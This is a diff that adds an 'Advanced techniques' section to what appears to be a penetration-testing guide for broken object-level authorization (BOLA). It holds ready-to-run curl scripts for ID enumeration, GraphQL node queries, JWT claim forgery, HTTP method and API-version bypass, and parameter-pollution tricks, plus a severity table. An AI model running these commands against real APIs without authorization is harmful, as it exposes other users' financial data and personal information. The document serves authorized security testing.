@@ -105,6 +105,120 @@ Each finding needs L3 curl evidence:
 - Clear demonstration that User A's token accessed User B's data
 - Timestamp correlation with traffic capture
 
+## Advanced techniques
+
+### BOLA exploitation patterns
+
+```bash
+# 1. Sequential ID enumeration
+for ID in $(seq 1001 1005); do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "ID=$ID → %{http_code} (%{size_download} bytes)\n" \
+    -H "Authorization: Bearer ${TOKEN_A}" \
+    "https://TARGET/api/users/$ID/profile"
+done
+
+# 2. UUID harvesting — extract IDs from other API responses
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/transactions" | grep -oP '"user_id"\s*:\s*"[^"]+"'
+
+# 3. GraphQL node() query with global relay IDs
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${TOKEN_A}" -H "Content-Type: application/json" \
+  -d '{"query":"{ node(id:\"VXNlcjoxMDAy\") { ... on User { id email phone balance } } }"}' \
+  "https://TARGET/graphql"
+
+# 4. Array injection — request multiple IDs at once
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/users?id[]=1001&id[]=1002&id[]=1003"
+
+# 5. Wildcard/glob in ID fields
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/users/*/profile"
+```
+
+### JWT payload ID replacement
+
+```bash
+# If JWT signature isn't verified, swap user_id claim
+# Decode JWT payload (base64)
+echo "$JWT" | cut -d. -f2 | base64 -d 2>/dev/null | jq .
+# Change user_id, re-encode, keep original signature
+HEADER=$(echo "$JWT" | cut -d. -f1)
+PAYLOAD=$(echo "$JWT" | cut -d. -f2 | base64 -d | jq '.user_id = "VICTIM_ID"' | base64 -w0 | tr '+/' '-_' | tr -d '=')
+SIG=$(echo "$JWT" | cut -d. -f3)
+FORGED="${HEADER}.${PAYLOAD}.${SIG}"
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${FORGED}" \
+  "https://TARGET/api/user/profile"
+```
+
+### HTTP method tampering for BOLA bypass
+
+```bash
+# If GET is blocked, try other methods on same resource
+for METHOD in GET POST PUT PATCH DELETE HEAD OPTIONS; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -X $METHOD -o /dev/null -w "$METHOD → %{http_code}\n" \
+    -H "Authorization: Bearer ${TOKEN_A}" \
+    "https://TARGET/api/users/${VICTIM_ID}/profile"
+done
+
+# Method override headers
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "X-HTTP-Method-Override: GET" \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/users/${VICTIM_ID}/profile"
+```
+
+### API version bypass for BOLA
+
+```bash
+# Older API versions often lack authorization checks
+for VER in v1 v0 v2 v3 beta internal; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "/api/$VER/ → %{http_code}\n" \
+    -H "Authorization: Bearer ${TOKEN_A}" \
+    "https://TARGET/api/$VER/users/${VICTIM_ID}/profile"
+done
+```
+
+### Parameter pollution and encoding tricks
+
+```bash
+# Duplicate parameter — some frameworks take the last value
+curl -sS -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/profile?user_id=${OWN_ID}&user_id=${VICTIM_ID}"
+
+# URL-encoded ID
+curl -sS -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/users/%31%30%30%32/profile"
+
+# Unicode normalization
+curl -sS -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/users/１００２/profile"
+
+# JSON body override when ID is in URL
+curl -sS -X POST -H "Authorization: Bearer ${TOKEN_A}" \
+  -H "Content-Type: application/json" \
+  -d '{"user_id":"VICTIM_ID"}' \
+  "https://TARGET/api/users/${OWN_ID}/profile"
+```
+
+### Severity assessment
+
+| Access achieved | Impact | Severity |
+|---|---|---|
+| Read another user's financial data (balance, transactions) | Direct financial data exposure | Critical |
+| Write operations on another user's resources | Data integrity compromise | Critical |
+| Read another user's PII (name, email, phone, address) | Privacy violation | High |
+| Read non-sensitive data of other users | Information disclosure | Medium |
+| Confirm existence of other user IDs | User enumeration | Low |
+| Access own data via unintended path (no cross-user) | Informational | Info |
+
 ## Constraints
 
 - Do not modify or delete other users' data
